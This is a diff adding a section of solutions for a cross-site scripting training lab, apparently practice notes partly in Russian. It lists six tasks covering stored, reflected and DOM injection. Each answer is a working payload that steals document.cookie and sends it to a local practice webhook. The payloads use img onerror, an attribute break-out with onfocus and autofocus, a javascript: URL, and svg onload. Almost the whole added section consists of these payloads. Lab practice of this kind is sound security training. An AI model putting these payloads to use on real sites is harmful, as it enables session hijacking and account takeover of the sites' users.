@@ -201,6 +201,54 @@ DARK"}; alert(1); //
 javascript:alert(1)
 ```
 
+# LAB3
+
+Stored, reflected, DOM — разные точки входа
+Exfil: <img src>, fetch, new Image()
+Webhook /practice/3/hook — журнал перехватов
+
+Задания (кратко)
+
+1. Почта поддержки
+2. Поиск заказа
+3. Заметка в hash
+4. Имя оператора
+5. Редирект
+6. Статус (DOM)
+
+## TASK1
+```
+<img src=x onerror="new Image().src='http://localhost:3847/practice/3/hook?lab=1&c='+encodeURIComponent(document.cookie)">
+```
+
+## TASK2
+```
+" onfocus="new Image().src='http://localhost:3847/practice/3/hook?lab=2&c='+encodeURIComponent(document.cookie)" autofocus x="
+```
+
+## TASK3
+```
+<img src=x onerror="new Image().src='http://localhost:3847/practice/3/hook?lab=3&c='+encodeURIComponent(document.cookie)">
+```
+
+
+## TASK4
+```
+"><img src="x" onerror="new Image().src='http://localhost:3847/practice/3/hook?lab=4&c='+encodeURIComponent(document.cookie)">
+```
+webhook site for cookie
+
+## TASK5
+```
+javascript:void(new Image().src='http://localhost:3847/practice/3/hook?lab=5&c='+encodeURIComponent(document.cookie))
+```
+
+## TASK6
+```
+<img src=x onerror="new Image().src='http://localhost:3847/practice/3/hook?lab=6&c='+encodeURIComponent(document.cookie)">
+<svg/onload="new Image().src='http://localhost:3847/practice/3/hook?lab=6&c='+encodeURIComponent(document.cookie)">
+```
+
 
 
 
